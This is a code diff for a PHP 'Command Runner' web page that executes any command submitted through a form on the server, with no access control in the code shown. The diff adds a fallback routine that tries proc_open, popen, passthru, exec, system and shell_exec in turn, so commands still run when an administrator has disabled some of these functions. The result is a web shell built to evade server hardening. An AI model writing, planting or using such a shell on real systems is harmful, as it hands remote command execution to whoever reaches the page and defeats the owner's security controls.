@@ -1,35 +1,88 @@
 <?php
 $output = '';
 $error  = '';
+$used   = '';
 
-// Check if shell_exec is usable at all
-$disabled = array_map('trim', explode(',', ini_get('disable_functions')));
-if (in_array('shell_exec', $disabled, true)) {
-    $error = 'shell_exec is disabled in php.ini (disable_functions).';
-} elseif (!function_exists('shell_exec')) {
-    $error = 'shell_exec does not exist in this PHP build.';
-} elseif (isset($_POST['cmd'])) {
+/* ---------- helper: is a function callable? ---------- */
+function usable(string $fn): bool {
+    if (!function_exists($fn)) return false;
+    $disabled = array_map('trim', explode(',', (string) ini_get('disable_functions')));
+    return !in_array($fn, $disabled, true);
+}
+
+/* ---------- helper: pick the first working runner ---------- */
+function run_command(string $cmd, string &$used): ?string {
+    // 1. proc_open (most reliable, gives stdout+stderr)
+    if (usable('proc_open')) {
+        $descriptors = [1 => ['pipe','w'], 2 => ['pipe','w']];
+        $proc = @proc_open($cmd, $descriptors, $pipes);
+        if (is_resource($proc)) {
+            $stdout = stream_get_contents($pipes[1]);
+            $stderr = stream_get_contents($pipes[2]);
+            fclose($pipes[1]); fclose($pipes[2]);
+            proc_close($proc);
+            $used = 'proc_open';
+            return $stdout . ($stderr !== '' ? "\n[stderr]\n" . $stderr : '');
+        }
+    }
+    // 2. popen
+    if (usable('popen')) {
+        $h = @popen($cmd . ' 2>&1', 'r');
+        if (is_resource($h)) {
+            $out = stream_get_contents($h);
+            pclose($h);
+            $used = 'popen';
+            return $out;
+        }
+    }
+    // 3. passthru (writes directly to output — capture via ob)
+    if (usable('passthru')) {
+        ob_start();
+        @passthru($cmd . ' 2>&1');
+        $used = 'passthru';
+        return ob_get_clean();
+    }
+    // 4. exec (returns last line only by default; use array form)
+    if (usable('exec')) {
+        $lines = [];
+        @exec($cmd . ' 2>&1', $lines);
+        $used = 'exec';
+        return implode("\n", $lines);
+    }
+    // 5. system (same caveat as passthru)
+    if (usable('system')) {
+        ob_start();
+        @system($cmd . ' 2>&1');
+        $used = 'system';
+        return ob_get_clean();
+    }
+    // 6. shell_exec (in case it wasn't actually disabled)
+    if (usable('shell_exec')) {
+        $used = 'shell_exec';
+        return @shell_exec($cmd . ' 2>&1');
+    }
+    // 7. backticks — these use shell_exec under the hood, so same fate
+    // (skipped: it's the same function)
+
+    return null;
+}
+
+/* ---------- main ---------- */
+if (isset($_POST['cmd'])) {
     $raw = trim($_POST['cmd']);
     if ($raw !== '') {
         $parts = preg_split('/\s+/', $raw);
+        $cmd   = implode(' ', array_map('escapeshellarg', $parts));
 
-        // Resolve the binary path so we can report "not found" clearly
-        $bin = $parts[0];
-        $resolved = trim((string) shell_exec('command -v ' . escapeshellarg($bin) . ' 2>/dev/null'));
+        $result = run_command($cmd, $used);
 
-        if ($resolved === '') {
-            $error = "Command not found: {$bin}";
+        if ($result === null) {
+            $error = 'No execution function is available. '
+                   . 'shell_exec, proc_open, popen, passthru, exec and system are all disabled or missing.';
+        } elseif (trim($result) === '') {
+            $output = "(ran via {$used} — no output)";
         } else {
-            $cmd = implode(' ', array_map('escapeshellarg', $parts));
-            $out = shell_exec($cmd . ' 2>&1');
-
-            if ($out === null) {
-                $error = 'shell_exec returned null (command failed to start or output was discarded).';
-            } elseif (trim($out) === '') {
-                $output = "(command ran but produced no output)";
-            } else {
-                $output = $out;
-            }
+            $output = $result;
         }
     }
 }
@@ -42,14 +95,9 @@ if (in_array('shell_exec', $disabled, true)) {
 <title>Command Runner</title>
 <style>
     :root {
-        --bg: #0f172a;
-        --panel: #1e293b;
-        --border: #334155;
-        --text: #e2e8f0;
-        --accent: #38bdf8;
-        --accent-hover: #0ea5e9;
-        --danger: #f87171;
-        --output-bg: #020617;
+        --bg: #0f172a; --panel: #1e293b; --border: #334155;
+        --text: #e2e8f0; --accent: #38bdf8; --accent-hover: #0ea5e9;
+        --danger: #f87171; --ok: #4ade80; --output-bg: #020617;
     }
     * { box-sizing: border-box; }
     body {
@@ -61,14 +109,16 @@ if (in_array('shell_exec', $disabled, true)) {
         color: var(--text);
     }
     .container {
-        width: 100%; max-width: 640px;
+        width: 100%; max-width: 680px;
         background: var(--panel);
         border: 1px solid var(--border);
         border-radius: 14px;
         padding: 1.75rem;
         box-shadow: 0 20px 50px rgba(0, 0, 0, 0.45);
     }
-    h1 { margin: 0 0 1.25rem; font-size: 1.35rem; font-weight: 600; }
+    h1 { margin: 0 0 0.4rem; font-size: 1.35rem; font-weight: 600; }
+    .meta { margin: 0 0 1.25rem; font-size: 0.8rem; color: #94a3b8; }
+    .meta code { color: var(--ok); }
     form { display: flex; gap: 0.6rem; flex-wrap: wrap; }
     input[name="cmd"] {
         flex: 1 1 240px;
@@ -113,6 +163,8 @@ if (in_array('shell_exec', $disabled, true)) {
 <body>
 <div class="container">
     <h1>Command Runner</h1>
+    <p class="meta">Shell backend: <code><?= htmlspecialchars($used ?: 'none yet') ?></code></p>
+
     <form method="post">
         <input name="cmd" placeholder="ls / pwd / whoami ..." autocomplete="off" autofocus>
         <button type="submit">Run</button>
